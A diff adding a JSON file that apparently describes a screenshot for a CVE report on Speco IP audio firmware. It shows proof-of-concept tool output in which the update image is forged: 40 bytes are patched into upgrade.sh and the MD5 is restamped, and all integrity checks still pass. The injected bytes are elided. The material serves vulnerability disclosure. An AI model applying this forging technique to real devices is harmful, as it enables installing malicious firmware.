@@ -1,0 +1,19 @@
+{
+  "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/Speco/SPIP_IP_Audio_Series__B07-05/image/2.png",
+  "lang": "text",
+  "start_line": 1,
+  "hl_lines": [
+    10,
+    11,
+    13,
+    17,
+    23,
+    24,
+    35,
+    36,
+    38,
+    42
+  ],
+  "title": "DVFW container & JFFS2 verification (poc/dvfw_tool.py): header MD5 == MD5(payload), 1920/1920 JFFS2 inode CRCs valid before and after forge",
+  "code": "$ python3 -I poc/dvfw_tool.py inspect orig-app.bin\nmark    44564657\nmagic   55aa56ab\ncount   1\nflags   1\noff     60\naddr    8388608\nsize    3964160\nname    617070\nmd5     3dcf6395668107a7053da4c9318ed00b\npayload md5 computed : 3dcf6395668107a7053da4c9318ed00b\nheader md5 field     : 3dcf6395668107a7053da4c9318ed00b\nMD5 matches          : True\nsha256(payload)      : 57cad84c9685248ea057fd391205c20f2e1c6a53b23fd2011b8ae068a9e8ed87\njffs2 nodes          : {'0x2003': 61, '0xe001': 100, '0xe002': 1920}  sector_size=0x10000\ncompr types          : {'0x0': 69, '0x6': 1851}\ninode CRCs valid     : 1920/1920 (hdr_crc + node_crc@+64 + data_crc@+60)\n  node@0x000038 hdr_crc ok=True compr=0x00 csize=0 dsize=0\n  node@0x0000a8 hdr_crc ok=True compr=0x00 csize=0 dsize=0\n  node@0x00011c hdr_crc ok=True compr=0x00 csize=0 dsize=0\n\n$ python3 -I poc/dvfw_tool.py forge orig-app.bin forged.bin --file bin/upgrade.sh --at 12 --hex <40B>\npatched node @0x2f6ae4 (file 0x2f6b20) compr=0x00 csize=52 doff=0 : 40 bytes\nrestamped MD5 at 0x2c: 3dcf6395668107a7053da4c9318ed00b -> ef3d2065ee1bc855853237f2bf68713e\n\n$ python3 -I poc/dvfw_tool.py inspect forged.bin\nmark    44564657\nmagic   55aa56ab\ncount   1\nflags   1\noff     60\naddr    8388608\nsize    3964160\nname    617070\nmd5     ef3d2065ee1bc855853237f2bf68713e\npayload md5 computed : ef3d2065ee1bc855853237f2bf68713e\nheader md5 field     : ef3d2065ee1bc855853237f2bf68713e\nMD5 matches          : True\nsha256(payload)      : 227cc14571642fa67713ed88de93b036e4a8a3cfc833557a1cb2f5e3b1362419\njffs2 nodes          : {'0x2003': 61, '0xe001': 100, '0xe002': 1920}  sector_size=0x10000\ncompr types          : {'0x0': 69, '0x6': 1851}\ninode CRCs valid     : 1920/1920 (hdr_crc + node_crc@+64 + data_crc@+60)\n  node@0x000038 hdr_crc ok=True compr=0x00 csize=0 dsize=0\n  node@0x0000a8 hdr_crc ok=True compr=0x00 csize=0 dsize=0\n  node@0x00011c hdr_crc ok=True compr=0x00 csize=0 dsize=0\n"
+}
